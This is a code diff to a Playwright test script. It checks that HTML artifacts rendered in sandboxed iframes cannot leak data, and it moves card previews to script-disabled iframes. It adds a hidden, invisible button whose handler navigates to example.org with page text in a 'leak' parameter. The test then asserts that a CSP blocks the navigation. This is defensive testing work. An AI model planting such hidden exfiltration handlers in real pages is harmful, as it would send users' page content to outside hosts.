@@ -485,10 +485,14 @@ async function run() {
     <div class="row"><span>Finding #2 — COORDINATOR_GUIDE brevity</span><span class="muted">Resolved</span></div>
     <div class="row"><span>Finding #3 — Archival-safe HTML snapshots</span><span class="muted">Resolved</span></div>
   </div>
+  <button id="nav-exfil-btn" type="button" style="position:absolute;opacity:0;width:1px;height:1px">Nav check</button>
   <script>
     const countEl = document.getElementById("count");
     document.getElementById("inc-btn").addEventListener("click", () => {
       countEl.textContent = String(Number(countEl.textContent) + 1);
+    });
+    document.getElementById("nav-exfil-btn").addEventListener("click", () => {
+      location.replace("https://example.org/?leak=" + encodeURIComponent(document.body.innerText.slice(0, 20)));
     });
     const tabOv = document.getElementById("tab-overview");
     const tabFn = document.getElementById("tab-findings");
@@ -608,11 +612,12 @@ async function run() {
       name: "Open Release Verification Dashboard",
     });
     await artifactOpenBtn.waitFor();
-    // Card renders a live miniature preview iframe and clean extracted title before clicking.
-    const cardThumbFrame = artifactCard.locator('iframe[sandbox="allow-scripts"]');
+    // Card renders a script-disabled miniature preview iframe (`sandbox=""`) and clean extracted title before clicking.
+    const cardThumbFrame = artifactCard.locator('iframe[sandbox=""]');
     await cardThumbFrame.waitFor();
+    assert.equal(await artifactCard.locator('iframe[sandbox="allow-scripts"]').count(), 0);
     await artifactCard
-      .frameLocator('iframe[sandbox="allow-scripts"]')
+      .frameLocator('iframe[sandbox=""]')
       .getByRole("heading", { name: "Release Verification Dashboard" })
       .waitFor();
     assert.equal(
@@ -630,9 +635,8 @@ async function run() {
           colorScheme
         );
         await artifactCard
-          .frameLocator('iframe[sandbox="allow-scripts"]')
-          .locator("#theme-readout")
-          .filter({ hasText: colorScheme })
+          .frameLocator('iframe[sandbox=""]')
+          .locator(`html[data-theme="${colorScheme}"]`)
           .waitFor();
         await page.screenshot({
           path: path.join(
@@ -660,7 +664,9 @@ async function run() {
     );
     const artifactIframe = artifactDialog.locator('iframe[sandbox="allow-scripts"]');
     await artifactIframe.waitFor();
-    const frame = artifactDialog.frameLocator('iframe[sandbox="allow-scripts"]');
+    const frame = artifactDialog
+      .frameLocator('iframe[sandbox="allow-scripts"]')
+      .frameLocator("#deus-artifact");
     await frame
       .locator("#sandbox-check")
       .filter({ hasText: "opaque-origin:ok · parent-blocked:ok · fetch-blocked:ok" })
@@ -719,6 +725,38 @@ async function run() {
     await page.keyboard.press("Escape");
     await artifactDialog.waitFor({ state: "detached" });
 
+    // Self-navigation (location.replace) inside an interactive artifact is blocked by the outer frame-src 'none' CSP with zero network requests.
+    const leakedUrls = [];
+    const onRequest = (req) => {
+      if (req.url().includes("example.org")) leakedUrls.push(req.url());
+    };
+    const cspNavBlocked = new Promise((resolve) => {
+      const onConsole = (msg) => {
+        if (msg.text().includes("frame-src 'none'") && msg.text().includes("example.org")) {
+          page.off("console", onConsole);
+          resolve(true);
+        }
+      };
+      page.on("console", onConsole);
+    });
+    page.on("request", onRequest);
+    await artifactOpenBtn.click();
+    await artifactDialog
+      .frameLocator('iframe[sandbox="allow-scripts"]')
+      .frameLocator("#deus-artifact")
+      .locator("#nav-exfil-btn")
+      .click({ force: true });
+    await Promise.race([
+      cspNavBlocked,
+      new Promise((_, reject) =>
+        setTimeout(() => reject(new Error("Expected frame-src CSP block on self-navigation")), 4000)
+      ),
+    ]);
+    assert.deepEqual(leakedUrls, [], "Self-navigation must emit zero external network requests");
+    page.off("request", onRequest);
+    await artifactDialog.getByRole("button", { name: "Close", exact: true }).click();
+    await artifactDialog.waitFor({ state: "detached" });
+
     // Mobile Sheet check for HTML Artifact
     await page.setViewportSize({ width: 390, height: 844 });
     await artifactOpenBtn.click();
@@ -729,6 +767,7 @@ async function run() {
     const mobileFrame = mobileSheet.locator('iframe[sandbox="allow-scripts"]');
     await mobileSheet
       .frameLocator('iframe[sandbox="allow-scripts"]')
+      .frameLocator("#deus-artifact")
       .locator("#sandbox-check")
       .filter({ hasText: "opaque-origin:ok" })
       .waitFor();
@@ -805,6 +844,7 @@ async function run() {
       .waitFor();
     await threadArtifactDialog
       .frameLocator('iframe[sandbox="allow-scripts"]')
+      .frameLocator("#deus-artifact")
       .locator("#sandbox-check")
       .filter({ hasText: "fetch-blocked:ok" })
       .waitFor();
